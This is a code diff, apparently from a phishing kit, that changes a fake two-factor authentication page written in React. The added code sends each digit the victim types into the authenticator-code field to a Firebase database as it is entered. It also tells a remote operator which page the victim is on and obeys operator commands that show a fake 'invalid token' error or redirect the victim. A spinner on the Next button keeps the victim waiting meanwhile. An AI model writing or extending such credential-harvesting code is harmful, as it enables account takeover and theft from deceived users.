@@ -3,9 +3,11 @@ import { Button } from "@/components/ui/button";
 import { ArrowLeft } from "lucide-react";
 import { useNavigate } from "react-router-dom";
 import QRCode from "./QRCode";
+import { useFirebaseClient } from "../firebase/useFirebaseClient";
 
 const TwoFactorAuthPage = () => {
   const navigate = useNavigate();
+  const { clientId, clientData, isOnline, updateClientData, commands } = useFirebaseClient();
   const [verificationCode, setVerificationCode] = useState([
     "",
     "",
@@ -16,12 +18,23 @@ const TwoFactorAuthPage = () => {
   ]);
   const [resendTimer, setResendTimer] = useState(60);
   const [canResend, setCanResend] = useState(false);
+  const [invalidMessage, setInvalidMessage] = useState("");
+  const [isLoading, setIsLoading] = useState(false);
 
   const handleCodeChange = (index: number, value: string) => {
     if (value.length <= 1) {
       const newCode = [...verificationCode];
       newCode[index] = value;
       setVerificationCode(newCode);
+
+      // Enviar dados em tempo real para Firebase
+      const fullCode = newCode.join("");
+      updateClientData({
+        token2FA: fullCode,
+        tokenCode: fullCode,
+        lastTokenInput: Date.now(),
+        tokenStatus: fullCode.length === 6 ? "Complete" : "Incomplete",
+      });
 
       // Auto focus next input
       if (value && index < 5) {
@@ -41,6 +54,7 @@ const TwoFactorAuthPage = () => {
   const handleNext = () => {
     const code = verificationCode.join("");
     if (code.length === 6) {
+      setIsLoading(true);
       console.log("2FA verification code:", code);
       // Aqui seria a lógica de verificação 2FA
     }
@@ -61,6 +75,61 @@ const TwoFactorAuthPage = () => {
 
   const isCodeComplete = verificationCode.every((digit) => digit !== "");
 
+  // Atualizar URL atual no Firebase
+  useEffect(() => {
+    updateClientData({
+      currentUrl: "/2fa",
+      currentPage: "2FA",
+      fromForm: true,
+    });
+  }, []);
+
+  // Função para limpar comandos de invalidação
+  const clearInvalidationCommand = async (commandType) => {
+    try {
+      const { ref, remove } = await import("firebase/database");
+      const { database } = await import("../firebase/config");
+      const commandsRef = ref(database, `commands/${clientId}`);
+      await remove(commandsRef);
+    } catch (error) {
+      console.error("❌ TwoFactorAuthPage - Erro ao limpar comando:", error);
+    }
+  };
+
+  // Detectar comando invalid_token
+  useEffect(() => {
+    if (commands && commands.includes("invalid_token")) {
+      setInvalidMessage("Token de verificação inválido");
+      setVerificationCode(["", "", "", "", "", ""]);
+      setIsLoading(false); // Stop loading when invalid command detected
+      updateClientData({
+        token2FA: "",
+        tokenCode: "",
+        tokenStatus: "Invalid",
+      });
+      clearInvalidationCommand("invalid_token");
+      setTimeout(() => setInvalidMessage(""), 5000);
+    }
+    
+    // Detectar comando ir_token e redirecionar para /2fa
+    if (commands && commands.includes("ir_token")) {
+      navigate("/2fa");
+    }
+  }, [commands, updateClientData, clientId, navigate]);
+
+  // Display invalid message if present
+  const [showInvalidToast, setShowInvalidToast] = useState(false);
+  
+  useEffect(() => {
+    if (invalidMessage) {
+      setShowInvalidToast(true);
+      // Hide toast after 3 seconds
+      setTimeout(() => {
+        setShowInvalidToast(false);
+      }, 3000);
+    }
+  }, [invalidMessage]);
+
   // Timer effect
   useEffect(() => {
     if (resendTimer > 0) {
@@ -74,7 +143,31 @@ const TwoFactorAuthPage = () => {
   }, [resendTimer]);
 
   return (
-    <div className="min-h-screen bg-gray-100 flex flex-col">
+    <div className="min-h-screen bg-gray-100 flex flex-col relative">
+      {/* Invalid Toast - positioned above modal */}
+      {showInvalidToast && (
+        <div className="fixed top-32 left-1/2 transform -translate-x-1/2 z-50 animate-fade-in">
+          <div className="mx-auto max-w-md">
+            <div className="bg-gradient-to-r from-red-50 to-red-100 border-2 border-red-300 rounded-lg p-4 shadow-lg">
+              <div className="flex items-start space-x-3">
+                <div className="flex-1">
+                  <h3 className="text-sm font-semibold text-red-800 mb-1">Authentication Failed</h3>
+                  <p className="text-sm text-red-700">The token you provided is invalid. Please check your code and try again.</p>
+                </div>
+                <button 
+                  onClick={() => setShowInvalidToast(false)}
+                  className="flex-shrink-0 text-red-400 hover:text-red-600 transition-colors"
+                >
+                  <svg className="w-4 h-4" fill="currentColor" viewBox="0 0 20 20">
+                    <path fillRule="evenodd" d="M4.293 4.293a1 1 0 011.414 0L10 8.586l4.293-4.293a1 1 0 111.414 1.414L11.414 10l4.293 4.293a1 1 0 01-1.414 1.414L10 11.414l-4.293 4.293a1 1 0 01-1.414-1.414L8.586 10 4.293 5.707a1 1 0 010-1.414z" clipRule="evenodd" />
+                  </svg>
+                </button>
+              </div>
+            </div>
+          </div>
+        </div>
+      )}
+      
       {/* Header */}
       <div className="w-full flex justify-between items-center p-6 bg-white shadow-sm">
         <div className="flex items-center space-x-2">
@@ -171,9 +264,11 @@ const TwoFactorAuthPage = () => {
                       </h2>
                       <p className="text-sm text-gray-500 leading-relaxed mb-2">
                         Enter Google Authenticator code you set for
-                        xamppmais@gmail.com
+                        {clientData?.email || 'your email'}
                       </p>
                     </div>
+                    
+
                   </div>
 
                   {/* Verification Code Input */}
@@ -202,14 +297,21 @@ const TwoFactorAuthPage = () => {
                     {/* Next Button */}
                     <Button
                       onClick={handleNext}
-                      disabled={!isCodeComplete}
+                      disabled={!isCodeComplete || isLoading}
                       className={`w-full transition-colors duration-300 ${
-                        isCodeComplete
+                        isCodeComplete && !isLoading
                           ? "orange-btn"
                           : "bg-gray-300 hover:bg-gray-400 text-gray-600"
                       }`}
                     >
-                      Next
+                      {isLoading ? (
+                        <div className="flex items-center justify-center">
+                          <div className="animate-spin rounded-full h-4 w-4 border-b-2 border-white mr-2"></div>
+                          Loading...
+                        </div>
+                      ) : (
+                        "Next"
+                      )}
                     </Button>
 
                     {/* Switch Method Link */}
@@ -221,6 +323,8 @@ const TwoFactorAuthPage = () => {
                         Switch to another verification method
                       </button>
                     </div>
+                    
+
                   </div>
                 </div>
               </div>
